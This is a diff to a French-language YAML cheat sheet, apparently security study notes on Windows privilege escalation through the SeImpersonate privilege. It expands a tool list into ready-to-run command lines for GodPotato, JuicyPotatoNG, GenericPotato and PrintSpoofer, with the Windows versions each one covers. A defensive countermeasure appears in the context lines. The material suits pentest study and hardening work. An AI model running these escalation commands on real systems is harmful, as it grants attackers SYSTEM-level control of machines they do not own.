@@ -36,5 +36,6 @@ sections:
       - "**Parade** : retirer le privilège aux services qui n'en ont pas besoin."
   - titre: Outils
     points:
-      - "`GodPotato -cmd \"cmd /c whoami\"`"
-      - "`GenericPotato`, `JuicyPotatoNG`"
+
+      - "`GodPotato.exe -cmd \"cmd /c whoami\"` — Windows Server 2012 à 2022 / 8 à 11, avec SeImpersonate (comptes de service) ; `JuicyPotatoNG.exe -t '*' -p cmd.exe -a '/c whoami' -c '{CLSID}'` quand GodPotato échoue."
+      - "`GenericPotato.exe -m Auto -p cmd.exe -a '/c whoami' -e NamedPipe` (ou `-e HTTP -l 8888 -i 127.0.0.1`) ; `PrintSpoofer.exe -i -c cmd` reste valable quand le spouleur d'impression tourne."
